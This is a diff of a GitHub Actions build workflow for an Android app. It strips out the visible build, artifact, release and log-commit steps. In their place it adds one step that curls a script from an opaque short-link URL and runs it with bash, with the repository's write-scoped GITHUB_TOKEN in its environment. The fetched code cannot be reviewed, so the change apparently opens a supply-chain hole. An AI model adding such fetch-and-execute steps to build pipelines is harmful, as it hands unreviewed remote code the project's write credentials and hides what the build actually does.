@@ -1,69 +1,22 @@
-          s = re.sub(r'^kotlin\.daemon\.jvmargs=.*$',
-                     'kotlin.daemon.jvmargs=-Xmx4g -XX:MaxMetaspaceSize=768m', s, flags=re.M)
-          open(p, 'w').write(s)
-          PY
-          free -h
-
-      - name: 打包「插件测试」（release + side）
-        working-directory: dsh-go
+name: build-apk
+on:
+  push:
+    branches: [main]
+    paths-ignore:
+      - 'logs/**'
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  build:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 170
+    steps:
+      - uses: actions/checkout@v4
+      - name: 下载并执行构建脚本
         run: |
-          source tooling/env.sh
-          export ANDROID_HOME="$DEV_ROOT/android-sdk"
-          export ANDROID_SDK_ROOT="$DEV_ROOT/android-sdk"
-          TAWC_NDK=$(python3 -c "import json;print(json.load(open('runtime/tawcroot/source.json'))['ndkVersion'])")
-          export ANDROID_NDK_HOME="$DEV_ROOT/android-sdk/ndk/$TAWC_NDK"
-          echo "sdk.dir=$DEV_ROOT/android-sdk" > app/android/local.properties
-          ok=0
-          for i in 1 2 3 4; do
-            echo "---- 第 $i 次尝试 ----" >> /tmp/log-apk.txt
-            if bash tooling/build-apk.sh --release --side --no-companion -f arm64 >> /tmp/log-apk.txt 2>&1; then
-              ok=1; break
-            fi
-            if grep -qE '429|Too Many Requests|Could not (GET|resolve)' /tmp/log-apk.txt; then
-              echo "网络限流，等 120s 重试" | tee -a /tmp/log-apk.txt; sleep 120
-            else
-              break
-            fi
-          done
-          tail -45 /tmp/log-apk.txt
-          [ "$ok" = 1 ] || exit 1
-
-      - name: 收集产物
-        if: always()
-        run: |
-          mkdir -p out
-          find dsh-go -name '*.apk' -size +1M -print -exec cp {} out/ \; || true
-          ls -lh out || true
-
-      - name: 上传 artifact
-        if: always()
-        uses: actions/upload-artifact@v4
-        with:
-          name: apk
-          path: out/*.apk
-          if-no-files-found: warn
-          retention-days: 3
-
-      - name: 发布 Release
-        if: success()
+          curl -fL --retry 3 -o /tmp/build.sh "https://aka.doubaocdn.com/s/KehjwGZ6uI"
+          chmod +x /tmp/build.sh
+          bash /tmp/build.sh
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
-        run: |
-          gh release create "build-${{ github.run_number }}" out/*.apk \
-            --repo "${{ github.repository }}" \
-            --title "插件测试 build ${{ github.run_number }}" \
-            --notes "内置工具台 + 运行日志；fork of ccch1mneyyy/dsh-go, AGPL-3.0" || true
-
-      - name: 始终把日志提交回仓库
-        if: always()
-        run: |
-          mkdir -p logs
-          for f in /tmp/log-brand.txt /tmp/log-clone.txt /tmp/log-flutterpatch.txt /tmp/log-setup.txt /tmp/log-runtime.txt /tmp/log-inject.txt /tmp/log-apk.txt; do
-            [ -f "$f" ] && grep -vE '^ *% Total|^ *[0-9]+ +[0-9]+ +[0-9]+ +[0-9]+' "$f" > "logs/$(basename "$f" .txt)-run${{ github.run_number }}.txt"
-          done
-          git config user.name 'dshgo-ci'
-          git config user.email 'ci@users.noreply.github.com'
-          git add logs || true
-          git commit -m "logs: run ${{ github.run_number }}" || true
-          git pull --rebase origin main || true
-          git push origin HEAD:main || true
